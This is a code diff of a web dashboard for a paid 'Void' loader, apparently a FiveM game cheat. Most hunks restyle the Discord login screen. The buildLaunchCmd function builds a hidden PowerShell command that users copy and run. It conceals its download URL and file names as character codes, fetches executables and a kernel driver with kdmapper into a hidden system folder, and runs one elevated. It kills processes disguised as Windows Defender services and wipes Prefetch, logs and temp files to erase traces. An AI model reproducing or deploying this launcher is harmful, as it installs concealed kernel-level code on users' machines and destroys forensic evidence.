@@ -98,25 +98,101 @@
   .main { flex: 1; padding: 40px; overflow-y: auto; }
 
   /* ── VERIFY GATE ── */
+  @keyframes gateCardIn { from { opacity:0; transform:translateY(24px) scale(0.97); } to { opacity:1; transform:translateY(0) scale(1); } }
+  @keyframes orbFloat1 { 0%,100%{transform:translate(0,0) scale(1)} 50%{transform:translate(30px,-20px) scale(1.08)} }
+  @keyframes orbFloat2 { 0%,100%{transform:translate(0,0) scale(1)} 50%{transform:translate(-20px,25px) scale(0.94)} }
+  @keyframes borderGlow { 0%,100%{opacity:0.5} 50%{opacity:1} }
+  @keyframes shimmerSlide { from{transform:translateX(-100%)} to{transform:translateX(100%)} }
+  @keyframes featurePop { from{opacity:0;transform:translateX(-10px)} to{opacity:1;transform:translateX(0)} }
+  @keyframes iconPulse { 0%,100%{box-shadow:0 0 0 0 rgba(88,101,242,0.4)} 50%{box-shadow:0 0 0 14px rgba(88,101,242,0)} }
+
   #verifyGate {
     display: flex; flex-direction: column;
     align-items: center; justify-content: center;
-    min-height: 60vh; text-align: center; gap: 0;
+    min-height: 80vh; text-align: center; gap: 0;
+    position: relative; overflow: hidden;
   }
-  .verify-icon { font-size: 56px; margin-bottom: 20px; opacity: 0.8; }
-  .verify-title { font-size: 26px; font-weight: 800; letter-spacing: -1px; margin-bottom: 10px; }
-  .verify-sub {
-    font-size: 14px; color: var(--text-dim); margin-bottom: 36px;
-    max-width: 340px; line-height: 1.7;
+  .vg-orb1 {
+    position:absolute; width:400px; height:400px; border-radius:50%;
+    background:radial-gradient(circle, rgba(88,101,242,0.12) 0%, transparent 70%);
+    top:-80px; right:-60px; pointer-events:none;
+    animation: orbFloat1 8s ease-in-out infinite;
   }
+  .vg-orb2 {
+    position:absolute; width:320px; height:320px; border-radius:50%;
+    background:radial-gradient(circle, rgba(74,222,128,0.07) 0%, transparent 70%);
+    bottom:-60px; left:-40px; pointer-events:none;
+    animation: orbFloat2 10s ease-in-out infinite;
+  }
+  .vg-card {
+    position:relative; z-index:1;
+    background: rgba(10,10,10,0.85);
+    border: 1px solid rgba(255,255,255,0.08);
+    border-radius: 20px; padding: 44px 40px 40px;
+    max-width: 400px; width: 90%;
+    animation: gateCardIn 0.5s cubic-bezier(.22,.68,0,1.1) both;
+    backdrop-filter: blur(12px);
+  }
+  .vg-card::before {
+    content:''; position:absolute; inset:0; border-radius:20px;
+    padding:1px;
+    background: linear-gradient(135deg, rgba(88,101,242,0.5), rgba(255,255,255,0.05) 40%, rgba(74,222,128,0.3));
+    -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+    -webkit-mask-composite: xor; mask-composite: exclude;
+    animation: borderGlow 3s ease-in-out infinite;
+    pointer-events:none;
+  }
+  .vg-icon-wrap {
+    width:64px; height:64px; border-radius:16px;
+    background: rgba(88,101,242,0.15); border: 1px solid rgba(88,101,242,0.3);
+    display:flex; align-items:center; justify-content:center;
+    margin: 0 auto 20px; animation: iconPulse 2.5s ease-in-out infinite;
+  }
+  .vg-icon-wrap svg { width:30px; height:30px; }
+  .vg-eyebrow {
+    font-size:10px; font-weight:800; letter-spacing:3px; text-transform:uppercase;
+    color:var(--discord); margin-bottom:10px; opacity:0.8;
+  }
+  .vg-title {
+    font-size:24px; font-weight:900; letter-spacing:-0.5px; margin-bottom:8px; color:var(--text);
+  }
+  .vg-sub {
+    font-size:13px; color:var(--text-dim); margin-bottom:28px; line-height:1.7; max-width:300px; margin-left:auto; margin-right:auto;
+  }
+  .vg-features {
+    display:flex; flex-direction:column; gap:8px; margin-bottom:28px; text-align:left;
+  }
+  .vg-feature {
+    display:flex; align-items:center; gap:10px;
+    font-size:12px; color:var(--text-dim);
+    opacity:0; animation: featurePop 0.4s cubic-bezier(.22,.68,0,1.1) forwards;
+  }
+  .vg-feature:nth-child(1){animation-delay:0.15s}
+  .vg-feature:nth-child(2){animation-delay:0.25s}
+  .vg-feature:nth-child(3){animation-delay:0.35s}
+  .vg-feature-dot {
+    width:24px; height:24px; border-radius:7px; flex-shrink:0;
+    display:flex; align-items:center; justify-content:center; font-size:12px;
+  }
+  .vg-feature-dot.green { background:rgba(74,222,128,0.12); border:1px solid rgba(74,222,128,0.25); color:#4ade80; }
+  .vg-feature-dot.blue  { background:rgba(88,101,242,0.12); border:1px solid rgba(88,101,242,0.25); color:#818cf8; }
+  .vg-feature-dot.amber { background:rgba(201,124,46,0.12); border:1px solid rgba(201,124,46,0.25); color:#c97c2e; }
+  .vg-divider { height:1px; background:var(--border); margin-bottom:24px; }
   .btn-discord {
-    display: inline-flex; align-items: center; gap: 10px;
-    padding: 14px 32px; background: var(--discord); color: #fff;
-    border-radius: 8px; font-size: 14px; font-weight: 700;
+    display: inline-flex; align-items: center; justify-content: center; gap: 10px;
+    padding: 14px 0; width:100%; background: var(--discord); color: #fff;
+    border-radius: 10px; font-size: 14px; font-weight: 700;
     text-decoration: none; transition: all 0.2s; letter-spacing: 0.3px;
-    border: none; cursor: pointer;
+    border: none; cursor: pointer; position:relative; overflow:hidden;
   }
-  .btn-discord:hover { background: #4752c4; transform: translateY(-2px); box-shadow: 0 8px 30px rgba(88,101,242,0.3); }
+  .btn-discord::after {
+    content:''; position:absolute; top:0; left:0; width:50%; height:100%;
+    background: linear-gradient(90deg,transparent,rgba(255,255,255,0.18),transparent);
+    animation: shimmerSlide 2.4s ease-in-out infinite;
+    transform: skewX(-15deg);
+  }
+  .btn-discord:hover { background: #4752c4; transform: translateY(-2px); box-shadow: 0 10px 40px rgba(88,101,242,0.4); }
+  .vg-terms { font-size:11px; color:var(--text-muted); margin-top:14px; line-height:1.6; }
 
   /* ── PANELS ── */
   #overviewBox, #keysBox, #productsBox { display: none; }
@@ -563,7 +639,7 @@
       </svg>
     </span>ID
   </a>
-  <a href="index.html" class="nav-back">← Back to site</a>
+  <a href="index.html" class="nav-back">&#8592; Back to site</a>
 </div>
 
 <div class="layout">
@@ -593,13 +669,36 @@
 
     <!-- VERIFY GATE -->
     <div id="verifyGate">
-      <div class="verify-icon">&#128274;</div>
-      <div class="verify-title">Login with Discord</div>
-      <div class="verify-sub">Authenticate with Discord to access your Void dashboard and manage your license.</div>
-      <button class="btn-discord" onclick="loginWithDiscord()">
-        <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
-        Login with Discord
-      </button>
+      <div class="vg-orb1"></div>
+      <div class="vg-orb2"></div>
+      <div class="vg-card">
+        <div class="vg-icon-wrap">
+          <svg viewBox="0 0 24 24" fill="currentColor" style="color:#818cf8"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
+        </div>
+        <div class="vg-eyebrow">Void Dashboard</div>
+        <div class="vg-title">Authenticate to continue</div>
+        <div class="vg-sub">Link your Discord account to access your license, manage your HWID, and launch Void.</div>
+        <div class="vg-features">
+          <div class="vg-feature">
+            <div class="vg-feature-dot green">&#9679;</div>
+            <span><strong style="color:var(--text)">License Management</strong> &#8212; view &amp; redeem keys</span>
+          </div>
+          <div class="vg-feature">
+            <div class="vg-feature-dot blue">&#9679;</div>
+            <span><strong style="color:var(--text)">HWID Reset</strong> &#8212; switch devices anytime</span>
+          </div>
+          <div class="vg-feature">
+            <div class="vg-feature-dot amber">&#9679;</div>
+            <span><strong style="color:var(--text)">Loader Access</strong> &#8212; copy your launch command</span>
+          </div>
+        </div>
+        <div class="vg-divider"></div>
+        <button class="btn-discord" onclick="loginWithDiscord()">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
+          Continue with Discord
+        </button>
+        <div class="vg-terms">Secure OAuth2 login &nbsp;&#183;&nbsp; No password stored</div>
+      </div>
     </div>
 
     <!-- OVERVIEW -->
@@ -626,7 +725,7 @@
             <div class="lic-bar-wrap">
               <div class="lic-bar" id="licBar" style="width:0%"></div>
             </div>
-            <div class="lic-days-left" id="licDaysHint">—</div>
+            <div class="lic-days-left" id="licDaysHint">&#8212;</div>
           </div>
 
           <!-- Keys section -->
@@ -636,11 +735,11 @@
           <div class="lic-key-row">
             <span class="lic-key-badge">FIVEM</span>
             <div style="flex:1;min-width:0">
-              <div class="lic-key-val" id="licKeyVal">—</div>
+              <div class="lic-key-val" id="licKeyVal">&#8212;</div>
               <div class="lic-key-sub">Void License Key</div>
             </div>
             <span class="lic-key-plan-badge" id="licKeyPlanBadge">NONE</span>
-            <button class="lic-key-copy" onclick="copyLicKey(this)" title="Copy key">⍘</button>
+            <button class="lic-key-copy" onclick="copyLicKey(this)" title="Copy key">&#9048;</button>
           </div>
 
           <div id="launchCmdSection" style="display:none"></div>
@@ -653,11 +752,11 @@
             <div class="ov-meta">
               <div class="ov-meta-row">
                 <span class="ov-meta-label">Account</span>
-                <span class="ov-meta-val" id="ovMetaUser">—</span>
+                <span class="ov-meta-val" id="ovMetaUser">&#8212;</span>
               </div>
               <div class="ov-meta-row">
                 <span class="ov-meta-label">Discord ID</span>
-                <span class="ov-meta-val discord-id" id="ovMetaDiscord">—</span>
+                <span class="ov-meta-val discord-id" id="ovMetaDiscord">&#8212;</span>
               </div>
             </div>
             <div class="ov-divider"></div>
@@ -724,7 +823,7 @@
                 <div style="width:10px;height:10px;border-radius:50%;background:#ff5f57;box-shadow:0 0 6px rgba(255,95,87,0.5)"></div>
                 <div style="width:10px;height:10px;border-radius:50%;background:#febc2e;box-shadow:0 0 6px rgba(254,188,46,0.4)"></div>
                 <div style="width:10px;height:10px;border-radius:50%;background:#28c840;box-shadow:0 0 6px rgba(40,200,64,0.5)"></div>
-                <span style="font-size:11px;color:#333;margin-left:8px;font-family:'JetBrains Mono',monospace;letter-spacing:0.5px">void_loader — cmd.exe</span>
+                <span style="font-size:11px;color:#333;margin-left:8px;font-family:'JetBrains Mono',monospace;letter-spacing:0.5px">void_loader &#8212; cmd.exe</span>
               </div>
               <div style="font-size:10px;color:#2a4a2e;font-family:'JetBrains Mono',monospace;letter-spacing:1px;background:rgba(74,222,128,0.06);padding:3px 9px;border-radius:4px;border:1px solid rgba(74,222,128,0.1)">READY</div>
             </div>
@@ -738,7 +837,7 @@
             <!-- divider -->
             <div style="height:1px;background:linear-gradient(90deg,transparent,rgba(74,222,128,0.08),transparent);margin:0 20px"></div>
 
-            <!-- copy button — always visible, no countdown lock -->
+            <!-- copy button -->
             <div style="padding:14px 18px 18px">
               <button id="rkCopyBtn" onclick="rkCopyCommand(this)"
                 style="width:100%;padding:13px;border-radius:10px;border:1px solid rgba(74,222,128,0.2);background:rgba(74,222,128,0.06);color:#4ade80;font-size:13px;font-weight:800;letter-spacing:1px;cursor:pointer;font-family:inherit;display:flex;align-items:center;justify-content:center;gap:9px;transition:all 0.2s;text-transform:uppercase"
@@ -762,7 +861,7 @@
     <div id="productsBox">
       <div class="prod-header">
         <h1>Products</h1>
-        <p>Get a new license — instant delivery to your email</p>
+        <p>Get a new license &#8212; instant delivery to your email</p>
       </div>
       <div class="prod-grid">
 
@@ -937,11 +1036,11 @@
           <div class="hwid-meta">
             <div class="hwid-meta-row">
               <span class="hwid-meta-label">Device Status</span>
-              <span class="hwid-meta-val" id="hwidDeviceStatus">—</span>
+              <span class="hwid-meta-val" id="hwidDeviceStatus">&#8212;</span>
             </div>
             <div class="hwid-meta-row">
               <span class="hwid-meta-label">Last Reset</span>
-              <span class="hwid-meta-val" id="hwidLastReset">—</span>
+              <span class="hwid-meta-val" id="hwidLastReset">&#8212;</span>
             </div>
             <div class="hwid-meta-row">
               <span class="hwid-meta-label">Cooldown Period</span>
@@ -958,7 +1057,8 @@
         <!-- HWID COOLDOWN -->
         <div class="hwid-card">
           <div class="hwid-card-title">HWID Reset Cooldown</div>
-          <div class="hwid-card-sub">Keys locked for reset — waiting cooldown period</div>
+          <div class="hwid-card-sub">Keys locked for reset &#8212; waiting cooldown period</div>
+
           <div class="cooldown-empty">
             <div class="cooldown-check">&#9989;</div>
             <span>No keys in cooldown right now</span>
@@ -1054,7 +1154,6 @@ function rkCopyCommand(btn) {
   const cmd = buildLaunchCmd(currentUser.license_key);
   navigator.clipboard.writeText(cmd);
 
-  // flash green — button stays visible and clickable
   const prev = btn.innerHTML;
   btn.innerHTML = `<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg> Copied!`;
   btn.style.background = 'rgba(74,222,128,0.18)';
@@ -1082,9 +1181,11 @@ async function handleDiscordCallback(code, state) {
 
   const gate = document.getElementById('verifyGate');
   gate.innerHTML = `
-    <div class="verify-icon">&#9203;</div>
-    <div class="verify-title">Verifying...</div>
-    <div class="verify-sub">Connecting to Discord, wait a sec.</div>
+    <div class="vg-card" style="text-align:center">
+      <div style="font-size:32px;margin-bottom:16px">&#9203;</div>
+      <div class="vg-title">Verifying...</div>
+      <div class="vg-sub">Connecting to Discord, wait a sec.</div>
+    </div>
   `;
   gate.style.display = 'flex';
 
@@ -1097,10 +1198,12 @@ async function handleDiscordCallback(code, state) {
     const data = await res.json();
     if (!res.ok) {
       gate.innerHTML = `
-        <div class="verify-icon">&#10060;</div>
-        <div class="verify-title">Verification Failed</div>
-        <div class="verify-sub">${data.error || 'Discord auth failed. Try again.'}</div>
-        <button class="btn-discord" style="margin-top:20px" onclick="location.reload()">Retry</button>
+        <div class="vg-card" style="text-align:center">
+          <div style="font-size:32px;margin-bottom:16px">&#10060;</div>
+          <div class="vg-title">Verification Failed</div>
+          <div class="vg-sub">${data.error || 'Discord auth failed. Try again.'}</div>
+          <button class="btn-discord" style="margin-top:20px" onclick="location.reload()">Retry</button>
+        </div>
       `;
       return;
     }
@@ -1109,10 +1212,12 @@ async function handleDiscordCallback(code, state) {
     renderDash(data.user);
   } catch {
     gate.innerHTML = `
-      <div class="verify-icon">&#10060;</div>
-      <div class="verify-title">Connection Error</div>
-      <div class="verify-sub">Server offline. Try again later.</div>
-      <button class="btn-discord" style="margin-top:20px" onclick="location.reload()">Retry</button>
+      <div class="vg-card" style="text-align:center">
+        <div style="font-size:32px;margin-bottom:16px">&#10060;</div>
+        <div class="vg-title">Connection Error</div>
+        <div class="vg-sub">Server offline. Try again later.</div>
+        <button class="btn-discord" style="margin-top:20px" onclick="location.reload()">Retry</button>
+      </div>
     `;
   }
 }
@@ -1130,14 +1235,12 @@ function renderDash(user) {
   document.getElementById('verifyGate').style.display = 'none';
   switchTab('overview');
 
-  // Time-based greeting
   const hour = new Date().getHours();
   const tod = hour < 12 ? 'GOOD MORNING' : hour < 18 ? 'GOOD AFTERNOON' : 'GOOD EVENING';
   const displayName = user.discord_username || user.username;
   document.getElementById('ovGreeting').textContent = `${tod}, ${displayName.toUpperCase()}`;
   document.getElementById('ovGreetingSub').textContent = 'Welcome back to your Void dashboard';
 
-  // Sidebar
   const avatarEl = document.getElementById('ovAvatar');
   if (user.discord_id && user.avatar) {
     avatarEl.innerHTML = `<img src="https://cdn.discordapp.com/avatars/${user.discord_id}/${user.avatar}.png?size=128" alt="avatar" onerror="this.parentElement.textContent='${user.username.charAt(0).toUpperCase()}'">`;
@@ -1148,10 +1251,9 @@ function renderDash(user) {
     avatarEl.textContent = user.username.charAt(0).toUpperCase();
   }
   document.getElementById('ovMetaUser').textContent = user.discord_username || user.username;
-  document.getElementById('ovMetaDiscord').textContent = user.discord_id || '—';
+  document.getElementById('ovMetaDiscord').textContent = user.discord_id || '&#8212;';
   document.getElementById('ovLicCount').textContent = (user.plan && user.plan !== 'none' && user.status === 'active') ? '1' : '0';
 
-  // License card
   const licCard = document.getElementById('licCard');
   if (user.plan && user.plan !== 'none') {
     licCard.style.display = 'block';
@@ -1162,7 +1264,7 @@ function renderDash(user) {
 
     if (user.plan === 'lifetime' || !user.expires_at) {
       document.getElementById('licProgressLeft').textContent = 'Lifetime';
-      document.getElementById('licProgressPct').textContent = '∞';
+      document.getElementById('licProgressPct').textContent = '&#8734;';
       document.getElementById('licBar').style.width = '100%';
       document.getElementById('licDaysHint').textContent = 'Never expires';
     } else {
@@ -1174,25 +1276,24 @@ function renderDash(user) {
       document.getElementById('licBar').style.width = `${pct}%`;
       document.getElementById('licDaysHint').textContent = user.expires_at
         ? `Expires ${new Date(user.expires_at).toLocaleDateString('en-GB', { day: 'numeric', month: 'short', year: 'numeric' })}`
-        : '—';
+        : '&#8212;';
     }
   } else {
     licCard.style.display = 'none';
   }
 
-  // Key row
-  document.getElementById('licKeyVal').textContent = user.license_key || 'No key — redeem one in Key Settings';
+  document.getElementById('licKeyVal').textContent = user.license_key || 'No key &#8212; redeem one in Key Settings';
   document.getElementById('licKeyPlanBadge').textContent = user.plan ? user.plan.toUpperCase() : 'NONE';
 
-  // Launch command — only show when there's an active license key
   const launchSection = document.getElementById('launchCmdSection');
   if (user.license_key && user.plan !== 'none') {
     launchSection.style.display = 'block';
     const previewEl = document.getElementById('launchCmdPreview');
-    // show truncated preview so user knows what to expect
-    const cmd = buildLaunchCmd(user.license_key);
-    previewEl.textContent = cmd.slice(0, 70) + '…';
-    previewEl.title = cmd; // full cmd on hover
+    if (previewEl) {
+      const cmd = buildLaunchCmd(user.license_key);
+      previewEl.textContent = cmd.slice(0, 70) + '...';
+      previewEl.title = cmd;
+    }
   } else {
     launchSection.style.display = 'none';
   }
@@ -1209,7 +1310,7 @@ function populateHwidSelect() {
     sel.appendChild(opt);
     sel.value = currentUser.license_key;
     document.getElementById('hwidDeviceStatus').textContent = currentUser.hwid_bound ? 'Device linked' : 'No device linked yet';
-    document.getElementById('hwidLastReset').textContent = currentUser.hwid_resets > 0 ? `${currentUser.hwid_resets} reset(s) used` : '—';
+    document.getElementById('hwidLastReset').textContent = currentUser.hwid_resets > 0 ? `${currentUser.hwid_resets} reset(s) used` : '&#8212;';
   }
 }
 
@@ -1260,7 +1361,6 @@ function copyLicKey(btn) {
   setTimeout(() => { btn.textContent = '\u2358'; }, 2000);
 }
 
-// -- Obfuscated launcher ————————————————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
   return "powershell -W H -NoP -NonI -C \"try{$b=-join('104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(',')|ForEach-Object{[chAr][int]$_});$na=-join('108,111,97,100,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nb=-join('108,111,97,100,101,114,50,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nc=-join('109,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nd=-join('107,100,109,97,112,112,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$ne=-join('118,111,105,100,95,100,114,105,118,101,114,46,115,121,115'.Split(',')|ForEach-Object{[chAr][int]$_});$nf=-join('107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;$px=[System.IO.Path]::GetRandomFileName().Replace('.','');$fd=$env:ProgramData+'\\\\Microsoft\\\\Windows\\\\'+$px;$di=New-Item -ItemType Directory -Path $fd -Force;$di.Attributes='Hidden,System';iwr ($b+$na) -OutFile ($fd+'\\\\'+$na) -UseBasicParsing;iwr ($b+$nb) -OutFile ($fd+'\\\\'+$nb) -UseBasicParsing;iwr ($b+$nc) -OutFile ($fd+'\\\\'+$nc) -UseBasicParsing;iwr ($b+$nf) -OutFile ($fd+'\\\\'+$nd) -UseBasicParsing;iwr ($b+$ne) -OutFile ($fd+'\\\\'+$ne) -UseBasicParsing;Start-Process ($fd+'\\\\'+$nb) -WorkingDirectory $fd -Verb RunAs;$wf=$fd+'\\\\w.ps1';$ws=[string]::Concat('$d=',([char]34),$fd,([char]34),';$e=(Get-Date).AddMinutes(15);do{Start-Sleep 3;$p=Get-Process FiveM* -EA 0}while(-not $p -and (Get-Date)-lt $e);if($p){$p|Wait-Process};Get-Process ''WinDefSvc_*'' -EA 0|Stop-Process -Force -EA 0;Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0;if(Test-Path $d){Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0};$pf=''C:\\Windows\\Prefetch'';''LOADER'',''LOADER2'',''M.EXE'',''KDMAPPER'',''VOID_DRIVER'',''WINDEFSVC''|ForEach-Object{Get-ChildItem $pf -Filter ($_+''*'') -EA 0|Remove-Item -Force -EA 0};Remove-Item ($env:TEMP+''\\\\vdbg.log'') -Force -EA 0;Get-ChildItem $env:TEMP -Filter ''CryptSvc_*.exe'' -EA 0|Remove-Item -Force -EA 0;Get-ChildItem $env:TEMP -Filter ''WinDefSvc_*.exe'' -EA 0|Remove-Item -Force -EA 0');Set-Content $wf $ws;Start-Process powershell -ArgumentList ('-W H -NoP -NonI -File '+$wf) -WindowStyle Hidden}catch{$_ | Out-File $env:TEMP\\\\vdbg.log -Force}\"";
 }
@@ -1273,13 +1373,22 @@ function doLogout() {
   document.getElementById('productsBox').style.display = 'none';
   document.getElementById('verifyGate').style.display = 'flex';
   document.getElementById('verifyGate').innerHTML = `
-    <div class="verify-icon">&#128274;</div>
-    <div class="verify-title">Login with Discord</div>
-    <div class="verify-sub">Authenticate with Discord to access your Void dashboard and manage your license.</div>
-    <button class="btn-discord" onclick="loginWithDiscord()">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
-      Login with Discord
-    </button>
+    <div class="vg-orb1"></div>
+    <div class="vg-orb2"></div>
+    <div class="vg-card">
+      <div class="vg-icon-wrap">
+        <svg viewBox="0 0 24 24" fill="currentColor" style="color:#818cf8;width:30px;height:30px"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
+      </div>
+      <div class="vg-eyebrow">Void Dashboard</div>
+      <div class="vg-title">Authenticate to continue</div>
+      <div class="vg-sub">Link your Discord account to access your license, manage your HWID, and launch Void.</div>
+      <div class="vg-divider"></div>
+      <button class="btn-discord" onclick="loginWithDiscord()">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
+        Continue with Discord
+      </button>
+      <div class="vg-terms">Secure OAuth2 login &nbsp;&#183;&nbsp; No password stored</div>
+    </div>
   `;
 }
 
@@ -1313,7 +1422,6 @@ function closeBuyModal() {
 }
 
 function openTutVideo(url, title) {
-  // convert youtube watch url to embed
   const embed = url.replace('watch?v=', 'embed/') + '?autoplay=1&rel=0';
   const m = document.getElementById('tutModal');
   document.getElementById('tutModalTitle').textContent = title;
@@ -1368,7 +1476,7 @@ function closeTutModal() {
 </div>
 
 <script>
-// ── CSS Snow ──────────────────────────────────────────────────────────────────────
+// ── CSS Snow
 (function() {
   for (let i = 0; i < 90; i++) {
     const f = document.createElement('div');
